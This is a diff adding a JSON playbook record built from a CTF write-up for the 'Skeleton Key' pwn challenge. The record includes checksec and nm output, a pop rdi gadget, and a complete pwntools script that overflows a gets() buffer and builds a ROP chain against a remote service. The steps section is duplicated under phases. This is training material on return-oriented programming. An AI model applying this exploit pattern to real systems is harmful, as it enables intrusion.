@@ -1,0 +1,224 @@
+{
+  "id": "gems52-deadface-ctf-2026-writeups-efee4a2eefb1",
+  "technique_id": "TECH-95F5EE28CCA39FAA",
+  "name": "Skeleton Key",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Stage two of the same investigation: another binary, recovered from the same bulletproof hosting server, same author. This one has no password prompt at all, straight to business.",
+  "concept": "Reproduce the documented solution for Skeleton Key and recover the flag.",
+  "objective": "Reproduce the documented solution for Skeleton Key and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Step 1: Same checks, different shape",
+    "Step 2: Why a ROP gadget is needed this time",
+    "Step 3: Build the ROP chain",
+    "Flag"
+  ],
+  "flag_method": {
+    "method": "Lesson: Return-Oriented Programming lets an attacker reuse tiny snippets of the program's own code (\"gadgets\") to set up function arguments and bypass the NX (non-executable stack) protection entirely. ← Back to index",
+    "location": "Flag",
+    "format": "deadface{...}"
+  },
+  "lessons_learned": [],
+  "source": {
+    "repository": "Gems52/deadface-ctf-2026-writeups",
+    "url": "https://github.com/Gems52/deadface-ctf-2026-writeups/blob/ea9f891a7b86244656e60ddbad81cf3c8d8fe231/writeups/pwn/skeleton-key.md",
+    "author": "Gems52",
+    "license": "MIT",
+    "path": "writeups/pwn/skeleton-key.md",
+    "commit": "ea9f891a7b86244656e60ddbad81cf3c8d8fe231",
+    "retrieved_at": "2026-11-25T15:02:10.813815+00:00",
+    "content_sha256": "76296c1aa22b2240813bad8513cad70c91065bb59fea76809fd68dfcf50b9943",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "playbook_sha256": "708f812eff95f1bd39a056108d23261c8e1877857b0dbbd5d36c88e330aa3ab4",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/Gems52/deadface-ctf-2026-writeups/blob/ea9f891a7b86244656e60ddbad81cf3c8d8fe231/writeups/pwn/skeleton-key.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Gems52/deadface-ctf-2026-writeups/blob/ea9f891a7b86244656e60ddbad81cf3c8d8fe231/writeups/pwn/skeleton-key.md"
+  ],
+  "source_repository": "Gems52/deadface-ctf-2026-writeups",
+  "author": "Gems52",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T15:02:10.813891+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Skeleton Key",
+      "rop",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "step-1-same-checks-different-shape",
+      "phase": "analysis",
+      "title": "Step 1: Same checks, different shape",
+      "action": "Reading main() shows the vulnerability sits right there, with no password gate in front of it: it reads input straight into a 64-byte stack buffer with gets(). The target this time is Wretched_Lock(int code), a function that checks whether its single integer argument equals the constant 0xdeadc0de, and if so, opens and prints the flag file. It is never called from main(), so it must be called directly.",
+      "purpose": "",
+      "precondition": "",
+      "command": "checksec --file=Skeleton_Key\nStack: No canary found\nNX:    NX enabled\nPIE:   No PIE\n\nnm Skeleton_Key | grep ' T '\n0000000000401615 T gadgets\n0000000000401578 T main\n0000000000401507 T Wretched_Lock",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "shows the vulnerability sits right there, with no password gate in front of it: it reads input straight into a 64-byte stack buffer with gets().",
+      "next_step": "Step 2: Why a ROP gadget is needed this time",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-2-why-a-rop-gadget-is-needed-this-time",
+      "phase": "analysis",
+      "title": "Step 2: Why a ROP gadget is needed this time",
+      "action": "Unlike the previous challenge, the target function cannot simply be jumped to; it expects an argument, and on x86-64 the first integer argument of a function is passed in the rdi register, not on the stack. rdi must be controlled before jumping into Wretched_Lock. The binary conveniently ships its own tiny helper for exactly this, found via nm and confirmed by disassembly: This two-instruction snippet is a classic \"ROP gadget\": it pops the next value on the stack into rdi, then returns to whatev\n\nDocumented artifact:\n0000000000401615 :\n  401615: 5f    pop rdi\n  401616: c3    ret",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "returns to whatever address comes right after it on the stack.",
+      "next_step": "Step 3: Build the ROP chain",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-3-build-the-rop-chain",
+      "phase": "analysis",
+      "title": "Step 3: Build the ROP chain",
+      "action": "A local test (confirming the local \"flag.txt could not be found\" error, proving the chain fired correctly) was run before launching the payload at the real remote service.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\ncontext.arch = 'amd64'\nr = remote('{target_ip}', 5002)\n\noffset = 0x40 + 8            # 64-byte buffer + saved rbp\npop_rdi = 0x401615           # pop rdi ; ret\nwretched_lock = 0x401507     # Wretched_Lock(int)\nmagic = 0xdeadc0de\n\npayload = b\"A\" * offset\npayload += p64(pop_rdi)\npayload += p64(magic)\npayload += p64(wretched_lock)\n\nr.sendline(payload)\nr.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "Lesson: Return-Oriented Programming lets an attacker reuse tiny snippets of the program's own code (\"gadgets\") to set up function arguments and bypass the NX (non-executable stack) protection entirely. ← Back to index\n\nDocumented artifact:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "Return-Oriented Programming lets an attacker reuse tiny snippets of the program's own code (\"gadgets\") to set up function arguments and bypass the NX (non-executable stack) protection entirely.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "step-1-same-checks-different-shape",
+      "phase": "analysis",
+      "title": "Step 1: Same checks, different shape",
+      "action": "Reading main() shows the vulnerability sits right there, with no password gate in front of it: it reads input straight into a 64-byte stack buffer with gets(). The target this time is Wretched_Lock(int code), a function that checks whether its single integer argument equals the constant 0xdeadc0de, and if so, opens and prints the flag file. It is never called from main(), so it must be called directly.",
+      "purpose": "",
+      "precondition": "",
+      "command": "checksec --file=Skeleton_Key\nStack: No canary found\nNX:    NX enabled\nPIE:   No PIE\n\nnm Skeleton_Key | grep ' T '\n0000000000401615 T gadgets\n0000000000401578 T main\n0000000000401507 T Wretched_Lock",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "shows the vulnerability sits right there, with no password gate in front of it: it reads input straight into a 64-byte stack buffer with gets().",
+      "next_step": "Step 2: Why a ROP gadget is needed this time",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-2-why-a-rop-gadget-is-needed-this-time",
+      "phase": "analysis",
+      "title": "Step 2: Why a ROP gadget is needed this time",
+      "action": "Unlike the previous challenge, the target function cannot simply be jumped to; it expects an argument, and on x86-64 the first integer argument of a function is passed in the rdi register, not on the stack. rdi must be controlled before jumping into Wretched_Lock. The binary conveniently ships its own tiny helper for exactly this, found via nm and confirmed by disassembly: This two-instruction snippet is a classic \"ROP gadget\": it pops the next value on the stack into rdi, then returns to whatev\n\nDocumented artifact:\n0000000000401615 :\n  401615: 5f    pop rdi\n  401616: c3    ret",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "returns to whatever address comes right after it on the stack.",
+      "next_step": "Step 3: Build the ROP chain",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "step-3-build-the-rop-chain",
+      "phase": "analysis",
+      "title": "Step 3: Build the ROP chain",
+      "action": "A local test (confirming the local \"flag.txt could not be found\" error, proving the chain fired correctly) was run before launching the payload at the real remote service.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\ncontext.arch = 'amd64'\nr = remote('{target_ip}', 5002)\n\noffset = 0x40 + 8            # 64-byte buffer + saved rbp\npop_rdi = 0x401615           # pop rdi ; ret\nwretched_lock = 0x401507     # Wretched_Lock(int)\nmagic = 0xdeadc0de\n\npayload = b\"A\" * offset\npayload += p64(pop_rdi)\npayload += p64(magic)\npayload += p64(wretched_lock)\n\nr.sendline(payload)\nr.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "phase": "flag_recovery",
+      "title": "Flag",
+      "action": "Lesson: Return-Oriented Programming lets an attacker reuse tiny snippets of the program's own code (\"gadgets\") to set up function arguments and bypass the NX (non-executable stack) protection entirely. ← Back to index\n\nDocumented artifact:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "Return-Oriented Programming lets an attacker reuse tiny snippets of the program's own code (\"gadgets\") to set up function arguments and bypass the NX (non-executable stack) protection entirely.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "checksec",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T15:02:10.840289+00:00",
+  "updated_at": "2026-11-25T16:19:42.919399+00:00"
+}
